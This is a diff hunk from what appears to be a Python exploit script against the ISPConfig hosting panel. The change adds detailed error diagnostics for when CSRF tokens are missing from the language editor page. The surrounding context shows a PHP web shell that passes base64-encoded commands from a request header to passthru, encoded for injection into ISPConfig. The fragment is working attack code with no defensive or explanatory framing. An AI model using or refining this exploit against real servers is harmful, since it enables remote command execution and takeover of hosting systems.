@@ -224,7 +224,21 @@ def exploit_ispconfig(password: str) -> str:
     csrf_id = re.search(r'_csrf_id" value="([^"]+)"', edit.text)
     csrf_key = re.search(r'_csrf_key" value="([^"]+)"', edit.text)
     if not csrf_id or not csrf_key:
-        raise RuntimeError("ISPConfig language editor did not return CSRF tokens")
+        title_match = re.search(r"<title[^>]*>(.*?)</title>", edit.text, re.I | re.S)
+        title = re.sub(r"\\s+", " ", title_match.group(1)).strip() if title_match else "(none)"
+        visible = re.sub(r"(?is)<script.*?</script>|<style.*?</style>", "", edit.text)
+        visible = re.sub(r"(?s)<[^>]+>", " ", visible)
+        excerpt = re.sub(r"\\s+", " ", visible)[:240]
+        raise RuntimeError(
+            "ISPConfig editor CSRF missing: "
+            + "login_status=" + str(login.status_code)
+            + " login_url=" + login.url
+            + " cookie_names=" + repr(list(session.cookies.keys()))
+            + " editor_status=" + str(edit.status_code)
+            + " editor_url=" + edit.url
+            + " title=" + repr(title)
+            + " body_excerpt=" + repr(excerpt)
+        )
 
     shell = b"<?php print('____'); passthru(base64_decode($_SERVER['HTTP_C'])); print('____'); ?>"
     shell_b64 = base64.b64encode(shell).decode("ascii")
